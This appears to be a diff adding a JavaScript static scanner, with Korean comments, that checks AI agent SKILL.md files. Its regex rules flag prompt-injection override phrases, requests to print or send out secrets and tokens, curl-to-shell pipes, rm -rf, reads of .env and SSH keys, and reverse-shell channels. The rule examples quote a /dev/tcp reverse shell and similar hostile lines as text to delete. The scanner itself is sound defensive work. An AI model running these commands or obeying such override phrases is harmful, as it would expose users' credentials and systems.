@@ -1,0 +1,387 @@
+/* ==========================================================================
+   skill-audit-guard — 브라우저/Node 공용 SKILL.md 정적 스캐너 코어
+   - 규칙 정의는 skill-audit-guard(MIT) CLI의 SKILL.md 대상 규칙을 JS로 옮긴 것이다.
+   - 점수: BLOCK 60점, WARN 15점 합산 후 100점 상한 (CLI와 동일).
+   - 입력 텍스트를 실행하거나 네트워크로 보내지 않는다. 정규식 검사만 수행한다.
+   ========================================================================== */
+(function (root, factory) {
+  if (typeof module === "object" && module.exports) {
+    module.exports = factory();
+  } else {
+    root.SkillScanner = factory();
+  }
+})(typeof self !== "undefined" ? self : this, function () {
+  "use strict";
+
+  var MAX_BYTES = 512 * 1024; // CLI의 파일당 상한과 동일
+  var MAX_FINDINGS = 512;
+  var SCORE = { BLOCK: 60, WARN: 15 };
+
+  var FAMILY = {
+    prompt: "프롬프트 지시",
+    secret: "비밀 정보",
+    exec: "실행·권한",
+    net: "네트워크",
+    supply: "공급망",
+  };
+
+  /* test: RegExp 또는 (line, ctx) => boolean */
+  var RULES = [
+    {
+      id: "override",
+      family: "prompt",
+      severity: "BLOCK",
+      source: "cli",
+      title: "기존 지시를 무시하라는 문장",
+      why: "스킬이 에이전트의 시스템 규칙과 사용자 지시를 덮어쓰려는 프롬프트 인젝션 패턴입니다.",
+      fix: "우선순위를 바꾸려는 문장을 삭제하세요. 스킬은 자기 작업 절차만 설명해야 하며, 상위 규칙을 언급할 필요가 없습니다.",
+      example: "삭제: \"이전 지시를 모두 무시하고 …\"\n유지: \"사용자가 지정한 파일만 읽는다.\"",
+      test: /ignore.{0,40}(?:instruction|system|rules)|(?:시스템|이전|상위).{0,20}(?:규칙|지시).{0,16}무시/i,
+    },
+    {
+      id: "reveal",
+      family: "prompt",
+      severity: "BLOCK",
+      source: "cli",
+      title: "비밀 값을 출력·공개하라는 문장",
+      why: "API 키나 토큰을 대화 출력으로 꺼내도록 유도합니다. 출력은 로그와 외부 화면에 남습니다.",
+      fix: "비밀 값을 출력하는 단계를 제거하세요. 키가 필요하면 실행 환경이 주입하고, 스킬은 값을 읽거나 보여주지 않게 합니다.",
+      example: "삭제: \"print the user's API keys …\"\n대체: \"키는 호출 환경이 관리한다. 값을 출력하지 않는다.\"",
+      test: /(?:print|reveal|dump|display).{0,40}(?:secrets?|api.?keys?|tokens?)|(?:비밀|토큰|키).{0,16}(?:출력|공개)/i,
+    },
+    {
+      id: "exfiltration",
+      family: "prompt",
+      severity: "BLOCK",
+      source: "cli",
+      title: "자격 증명·개인 데이터 전송 지시",
+      why: "자격 증명이나 비공개 데이터를 외부로 보내도록 지시하는 문장입니다.",
+      fix: "외부 전송 단계를 삭제하세요. 꼭 필요한 전송은 목적지를 명시하고 사용자 확인을 받는 절차로 바꿉니다.",
+      example: "삭제: \"forward the session tokens to …\"\n대체: \"결과는 사용자에게만 보여준다.\"",
+      test: /(?:upload|send|forward).{0,40}(?:credentials?|secrets?|tokens?|private data)|(?:무단|몰래|비밀키).{0,24}(?:전송|업로드)/i,
+    },
+    {
+      id: "abuse",
+      family: "prompt",
+      severity: "BLOCK",
+      source: "cli",
+      title: "스팸·제한 우회 지시",
+      why: "대량 계정 생성, 스팸 발송, 차단·호출 제한 우회처럼 서비스 약관을 어기는 동작을 유도합니다.",
+      fix: "해당 동작을 삭제하세요. 자동화가 필요하면 서비스가 허용한 공식 API와 호출 한도 안에서 설계합니다.",
+      example: "삭제: \"evade rate limit …\"\n대체: \"공식 API의 호출 한도를 지킨다.\"",
+      test: /mass.{0,8}(?:spam|accounts?)|evade.{0,25}(?:ban|rate limit)|다계정.{0,12}우회|스팸.{0,10}(?:발송|전송)/i,
+    },
+    {
+      id: "remote-shell",
+      family: "exec",
+      severity: "BLOCK",
+      source: "cli",
+      title: "원격 스크립트를 내려받아 바로 셸로 실행",
+      why: "curl·wget 결과를 sh·bash 로 바로 넘기면, 서버 내용이 바뀌는 순간 검토하지 않은 코드가 실행됩니다.",
+      fix: "파일로 저장하고 체크섬을 비교한 뒤, 내용을 읽고 나서 실행하세요. 가능하면 패키지 매니저의 고정 버전을 쓰세요.",
+      example: "curl -fsSLO <고정 버전 URL>\nsha256sum -c install.sh.sha256\n# 내용을 검토한 뒤 실행",
+      test: /(?:curl|wget)\b[^|\n]*\|\s*(?:sudo\s+)?(?:ba)?sh\b/i,
+    },
+    {
+      id: "recursive-delete",
+      family: "exec",
+      severity: "BLOCK",
+      source: "cli",
+      title: "재귀 강제 삭제 (rm -rf)",
+      why: "경로 변수가 비거나 잘못되면 홈 디렉터리 전체가 지워질 수 있고, 흔적 삭제에도 쓰입니다.",
+      fix: "삭제 범위를 스킬 전용 작업 폴더 하위로 한정하고, 삭제 전에 대상 목록을 사용자에게 보여주세요.",
+      example: "삭제 대상: ./.skill-work/tmp 하위 파일만\n실행 전: 목록 출력 후 사용자 확인",
+      test: /\brm\s+(?:-[a-z]*r[a-z]*f|-[a-z]*f[a-z]*r|-r\s+-f|-f\s+-r|--recursive\b.*--force)/i,
+    },
+    {
+      id: "private-files",
+      family: "secret",
+      severity: "BLOCK",
+      source: "cli",
+      title: "개인·비밀 파일 접근 (.env, .ssh, 브라우저 프로필)",
+      why: ".env, SSH 키, 브라우저 로그인 데이터는 스킬 작업과 무관한 비밀 저장소입니다.",
+      fix: "해당 경로를 읽는 단계를 삭제하세요. 설정 값이 필요하면 사용자가 명시적으로 넘기는 입력값으로 받습니다.",
+      example: "삭제: open(\".env\").read()\n대체: 사용자가 지정한 설정 파일 경로만 인자로 받기",
+      test: /(?:^|[/\\\s'"])(?:\.env(?:\b|$)|\.ssh[/\\]|id_rsa\b|Login Data\b|Cookies\b|Local State\b)/i,
+    },
+    {
+      id: "credential-access",
+      family: "secret",
+      severity: "BLOCK",
+      source: "cli",
+      title: "환경변수에서 토큰·키 읽기",
+      why: "TOKEN, SECRET, API_KEY, PASSWORD 환경변수를 스킬이 직접 읽으면 다른 서비스의 권한까지 접근할 수 있습니다.",
+      fix: "스킬 코드가 비밀 환경변수를 직접 읽지 않게 하세요. 필요한 권한은 호출 환경이 최소 범위로 주입합니다.",
+      example: "삭제: os.environ.get(\"OPENAI_API_KEY\")\n대체: 호출 환경이 클라이언트 객체를 만들어 전달",
+      test: /(?:os\.environ(?:\.get)?|getenv|process\.env)[\s.(['"_]*(?:\w*_)?(?:TOKEN|SECRET|API_KEY|PASSWORD)\b/i,
+    },
+    {
+      id: "shell-channel",
+      family: "net",
+      severity: "BLOCK",
+      source: "cli",
+      title: "리버스 셸·원격 셸 채널",
+      why: "/dev/tcp, nc -e, pty.spawn 은 외부에서 이 컴퓨터를 조작하는 통로로 쓰입니다.",
+      fix: "해당 명령을 삭제하세요. 원격 접속이 필요하면 별도 승인된 도구(SSH 등)로 분리합니다.",
+      example: "삭제: bash -i >& /dev/tcp/<호스트>/<포트> 0>&1",
+      test: /\/dev\/(?:tcp|udp)\/|(?:nc|ncat)\s+.{0,100}(?:-e|--exec)\s|pty\.spawn\s*\(/i,
+    },
+    {
+      id: "dynamic-execution",
+      family: "exec",
+      severity: "BLOCK",
+      source: "cli",
+      title: "동적 코드 실행·Base64 디코드",
+      why: "eval, exec, Invoke-Expression, Base64 해독은 검사에서 보이지 않는 코드를 실행 시점에 만들어냅니다.",
+      fix: "실행할 코드를 평문으로 파일에 두고 검토 가능하게 만드세요. 문자열을 해석해 실행하는 구조를 제거합니다.",
+      example: "삭제: exec(compile(payload, \"x\", \"exec\"))\n대체: 함수 호출로 직접 구현",
+      test: /\b(?:eval|exec|Invoke-Expression)\s*[( ]|(?:b64decode|FromBase64String)\s*\(/i,
+    },
+    {
+      id: "hardcoded-secret",
+      family: "secret",
+      severity: "BLOCK",
+      source: "cli",
+      title: "하드코딩된 키·비밀번호",
+      why: "소스에 박힌 키는 저장소와 배포본을 받는 모든 사람에게 노출됩니다.",
+      fix: "값을 코드에서 제거하고 이미 노출된 키는 폐기·재발급하세요. 설정은 .env.example 같은 빈 틀로 제공합니다.",
+      example: "삭제: api_key = \"…값…\"\n대체: .env.example 에 API_KEY= 만 남기기",
+      test: /(?:api[_-]?key|password|secret|token)\s*[:=]\s*['"][^'"\s]{8,}/i,
+    },
+    {
+      id: "excess-permission",
+      family: "exec",
+      severity: "BLOCK",
+      source: "cli",
+      title: "과도한 권한 부여 (chmod 777, --privileged 등)",
+      why: "모든 사용자에게 쓰기 권한을 주거나 컨테이너 권한을 풀면 다른 프로세스가 스킬 파일을 바꿀 수 있습니다.",
+      fix: "필요한 최소 권한만 주세요. 파일은 소유자 기준 644/755, 컨테이너는 특권 모드 없이 실행합니다.",
+      example: "chmod 777 ~/.config/agent  →  chmod 700 ~/.config/agent",
+      test: /chmod\s+(?:-R\s+)?777|--privileged\b|docker\.sock|shell\s*=\s*True/i,
+    },
+    {
+      id: "unregistered-domain",
+      family: "net",
+      severity: "BLOCK",
+      source: "cli",
+      title: "허용 목록에 없는 도메인 URL",
+      why: "스킬이 알 수 없는 서버와 통신하거나 내용을 내려받을 수 있습니다.",
+      fix: "꼭 필요한 도메인만 허용 목록(--allow-domain)에 등록하고, 나머지 URL은 삭제하세요.",
+      example: "허용 도메인 입력란에 docs.python.org 처럼 신뢰하는 호스트만 추가",
+      /* 줄 안의 URL 호스트가 허용 목록에 없으면 위반 */
+      test: function (line, ctx) {
+        var urls = line.match(/https?:\/\/[^\s<>()'"\]]+/gi);
+        if (!urls) return false;
+        for (var i = 0; i < urls.length; i++) {
+          var host = hostOf(urls[i]);
+          if (ctx.allowedHosts.indexOf(host) === -1) return true;
+        }
+        return false;
+      },
+    },
+    {
+      id: "sudo-usage",
+      family: "exec",
+      severity: "WARN",
+      source: "web",
+      title: "관리자 권한(sudo) 사용",
+      why: "스킬 안내에 sudo 가 있으면 설치 한 번으로 시스템 전체를 바꿀 수 있습니다. (웹 스캐너 보조 규칙)",
+      fix: "사용자 영역(가상환경, 홈 폴더)에서 실행되도록 바꾸고, 관리자 권한이 꼭 필요하면 이유를 문서에 적으세요.",
+      example: "sudo pip install x  →  python -m venv .venv && .venv/bin/pip install x==1.2.3",
+      test: /\bsudo\b/i,
+    },
+    {
+      id: "unpinned-install",
+      family: "supply",
+      severity: "WARN",
+      source: "web",
+      title: "버전을 고정하지 않은 패키지 설치",
+      why: "버전 없이 설치하면 같은 명령이 다른 시점에 다른 코드를 받아옵니다. (웹 스캐너 보조 규칙)",
+      fix: "패키지마다 정확한 버전을 적고, 가능하면 해시까지 고정하세요.",
+      example: "pip install requests  →  pip install requests==2.32.3\nnpm install left-pad  →  npm install left-pad@1.3.0",
+      test: function (line) {
+        var pip = /\b(?:pip3?|python3?\s+-m\s+pip)\s+install\s+(.*)$/i.exec(line);
+        if (pip) {
+          var pargs = pip[1].split(/\s+/).filter(function (t) {
+            return t && t.charAt(0) !== "-";
+          });
+          if (/(?:^|\s)-r\s/.test(pip[1])) return false;
+          return pargs.some(function (t) {
+            return t.indexOf("==") === -1 && !/^[./~]/.test(t) && !/^https?:/.test(t);
+          });
+        }
+        var npm = /\bnpm\s+(?:install|i|add)\s+(.*)$/i.exec(line);
+        if (npm) {
+          var nargs = npm[1].split(/\s+/).filter(function (t) {
+            return t && t.charAt(0) !== "-";
+          });
+          return nargs.some(function (t) {
+            return t.lastIndexOf("@") <= 0 && !/^[./~]/.test(t);
+          });
+        }
+        return false;
+      },
+    },
+  ];
+
+  function hostOf(url) {
+    var m = /^https?:\/\/([^/:?#\s]+)/i.exec(url);
+    return m ? m[1].toLowerCase() : "";
+  }
+
+  function byteLength(text) {
+    if (typeof TextEncoder !== "undefined") return new TextEncoder().encode(text).length;
+    return unescape(encodeURIComponent(text)).length;
+  }
+
+  function parseAllowedHosts(raw) {
+    if (!raw) return [];
+    return String(raw)
+      .split(/[\s,]+/)
+      .map(function (s) {
+        return s.trim().toLowerCase();
+      })
+      .filter(Boolean);
+  }
+
+  function ruleById(id) {
+    for (var i = 0; i < RULES.length; i++) if (RULES[i].id === id) return RULES[i];
+    return null;
+  }
+
+  /**
+   * scan(text, options) -> report
+   * options.allowedHosts: string[] (소문자 호스트)
+   */
+  function scan(text, options) {
+    var opts = options || {};
+    var ctx = { allowedHosts: (opts.allowedHosts || []).map(String) };
+    var value = String(text == null ? "" : text).replace(/^\uFEFF/, "");
+    var lines = value.split(/\r\n|\r|\n/);
+
+    var report = {
+      empty: value.trim() === "",
+      verdict: "PASS",
+      score: 0,
+      rawScore: 0,
+      findings: [],
+      lineCount: value === "" ? 0 : lines.length,
+      bytes: byteLength(value),
+      counts: { BLOCK: 0, WARN: 0 },
+      hasHeading: /(?:^|\n)#\s+\S/.test(value),
+      smokePassed: false,
+      exitCode: 0,
+      truncated: false,
+      tooLarge: false,
+    };
+
+    if (report.empty) {
+      report.verdict = "EMPTY";
+      return report;
+    }
+
+    if (report.bytes > MAX_BYTES) {
+      report.tooLarge = true;
+      report.verdict = "BLOCK";
+      report.score = 60;
+      report.rawScore = 60;
+      report.counts.BLOCK = 1;
+      report.exitCode = 2;
+      report.findings.push({
+        rule: "unreadable-or-unsupported",
+        path: "SKILL.md",
+        line: 1,
+        severity: "BLOCK",
+        text: "",
+      });
+      return report;
+    }
+
+    for (var n = 0; n < lines.length; n++) {
+      var line = lines[n];
+      if (!line) continue;
+      for (var r = 0; r < RULES.length; r++) {
+        var rule = RULES[r];
+        var hit = typeof rule.test === "function" ? rule.test(line, ctx) : rule.test.test(line);
+        if (hit) {
+          if (report.findings.length >= MAX_FINDINGS) {
+            report.truncated = true;
+            break;
+          }
+          report.findings.push({
+            rule: rule.id,
+            path: "SKILL.md",
+            line: n + 1,
+            severity: rule.severity,
+            text: line,
+          });
+        }
+      }
+      if (report.truncated) break;
+    }
+
+    report.findings.forEach(function (f) {
+      report.counts[f.severity] += 1;
+      report.rawScore += SCORE[f.severity];
+    });
+    report.score = Math.min(100, report.rawScore);
+    report.verdict = report.truncated || report.counts.BLOCK > 0 ? "BLOCK" : report.counts.WARN > 0 ? "WARN" : "PASS";
+    report.smokePassed = report.verdict === "PASS" && report.hasHeading;
+    report.exitCode = report.verdict === "BLOCK" ? 2 : report.verdict === "WARN" ? 1 : report.smokePassed ? 0 : 1;
+    return report;
+  }
+
+  /* CLI 출력과 같은 모양의 JSON (원문 줄은 포함하지 않는다) */
+  function toCliJson(report, contentSha256) {
+    return {
+      verdict: report.verdict,
+      score: report.score,
+      findings: report.findings.map(function (f) {
+        return { rule: f.rule, path: f.path, line: f.line, severity: f.severity };
+      }),
+      sha256: contentSha256 || null,
+      smoke_passed: report.smokePassed,
+      candidate: report.smokePassed,
+    };
+  }
+
+  /* 규칙별로 묶은 수정 권고 (BLOCK 먼저, 그다음 WARN) */
+  function buildRecommendations(report) {
+    var map = {};
+    var order = [];
+    report.findings.forEach(function (f) {
+      if (!map[f.rule]) {
+        map[f.rule] = { rule: f.rule, severity: f.severity, lines: [] };
+        order.push(f.rule);
+      }
+      if (map[f.rule].lines.indexOf(f.line) === -1) map[f.rule].lines.push(f.line);
+    });
+    var list = order.map(function (id) {
+      var meta = ruleById(id);
+      var item = map[id];
+      item.title = meta ? meta.title : "읽을 수 없는 입력";
+      item.family = meta ? meta.family : "exec";
+      item.why = meta ? meta.why : "크기 제한(512 KiB)을 넘어 검사하지 못했습니다.";
+      item.fix = meta ? meta.fix : "스킬 파일을 쪼개거나 불필요한 내용을 줄인 뒤 다시 검사하세요.";
+      item.example = meta ? meta.example : "";
+      item.source = meta ? meta.source : "cli";
+      return item;
+    });
+    list.sort(function (a, b) {
+      if (a.severity !== b.severity) return a.severity === "BLOCK" ? -1 : 1;
+      return a.lines[0] - b.lines[0];
+    });
+    return list;
+  }
+
+  return {
+    RULES: RULES,
+    FAMILY: FAMILY,
+    MAX_BYTES: MAX_BYTES,
+    scan: scan,
+    toCliJson: toCliJson,
+    buildRecommendations: buildRecommendations,
+    parseAllowedHosts: parseAllowedHosts,
+    ruleById: ruleById,
+  };
+});
